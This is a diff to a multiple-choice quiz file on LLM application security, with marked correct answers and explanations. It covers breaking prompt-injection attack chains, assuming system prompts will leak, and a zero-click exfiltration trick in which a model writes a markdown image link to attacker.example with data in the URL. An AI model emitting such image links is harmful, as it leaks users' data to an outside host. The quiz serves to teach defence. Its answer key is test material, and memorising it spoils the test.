@@ -135,16 +135,16 @@ Q: Which design change most directly breaks the attack chain for a web-page summ
 E: Without an exfiltration channel, injected instructions can't get the data out. Prompt wording only lowers the odds.
 
 Q: Why should you assume your system prompt will leak?
-+ Users can often coax a model into revealing it, so it must not contain secrets
-- System prompts are published by providers
-- Models are trained on your system prompt
-- It's only a risk with open-weight models
++ Users can often coax a model to reveal it
+- System prompts are published by the providers
+- Models are trained on the system prompts you write
+- It's only a risk with models whose weights are open
 E: Treat the system prompt as public: no credentials, no confidential logic.
 
 Q: A model writes `![](https://attacker.example/x.png?d=...)` into a chat reply. Why is this dangerous even if the user clicks nothing?
-+ The interface loads the image automatically, sending the data in the URL to the attacker's server
-- Images can contain viruses
++ Loading the image sends the data to the attacker
+- Images can contain viruses, which infect the computer as soon as they're shown
 - It makes the reply slower
 - The model will be retrained on it
-E: Auto-rendered images are a zero-click exfiltration channel. Only render images from allow-listed hosts.
+E: The interface loads it automatically, and the data is in the URL. Auto-rendered images are a zero-click exfiltration channel. Only render images from allow-listed hosts.
 :::
